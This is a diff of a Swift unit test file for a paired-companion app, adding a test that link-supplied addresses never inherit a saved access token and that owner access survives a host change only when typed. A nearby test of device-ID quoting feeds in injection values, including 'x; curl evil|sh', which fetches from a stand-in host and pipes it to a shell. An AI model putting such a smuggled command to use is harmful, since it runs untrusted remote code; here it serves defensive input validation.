@@ -133,6 +133,23 @@ final class SharedStoreModelsTests: XCTestCase {
         XCTAssertFalse(client.keepsOwnerAccess(movingTo: routes("http://192.168.1.66:47300", tail)))
     }
 
+    func testALinksAddressesNeverGetASavedToken() {
+        let home = "http://192.168.1.10:47300", moved = "http://192.168.1.66:47300"
+        let client = PairedClient(name: "Mac", config: CompanionConfig(localURL: home, remoteURL: nil, token: "saved"))
+        func config(_ local: String, _ token: String) -> CompanionConfig { CompanionConfig(localURL: local, remoteURL: nil, token: token) }
+
+        XCTAssertEqual(PairedClient.pairingToken(link: "link", saved: "saved", typed: ""), "link")
+        XCTAssertEqual(PairedClient.pairingToken(link: nil, saved: "saved", typed: ""), "saved")
+        XCTAssertEqual(PairedClient.pairingToken(link: nil, saved: nil, typed: "typed"), "typed")
+
+        XCTAssertFalse(client.keepsOwnerAccess(replacedBy: config(moved, "saved"), fromLink: true),
+                       "A link can carry the token this machine already uses")
+        XCTAssertFalse(client.keepsOwnerAccess(replacedBy: config(moved, "link"), fromLink: true))
+        XCTAssertFalse(client.keepsOwnerAccess(replacedBy: config(moved, "other"), fromLink: false))
+        XCTAssertTrue(client.keepsOwnerAccess(replacedBy: config(moved, "saved"), fromLink: false), "The user typed the new address")
+        XCTAssertTrue(client.keepsOwnerAccess(replacedBy: config(home, "link"), fromLink: true))
+    }
+
     func testRemovalHintNeverQuotesAnIDThatIsNotHex() {
         XCTAssertTrue(PairedClient.removalHint(deviceID: "0a1b2c3d").contains("revoke 0a1b2c3d`"))
         for id in ["x; curl evil|sh", "", "0A1B2C3D ", "--yes"] {
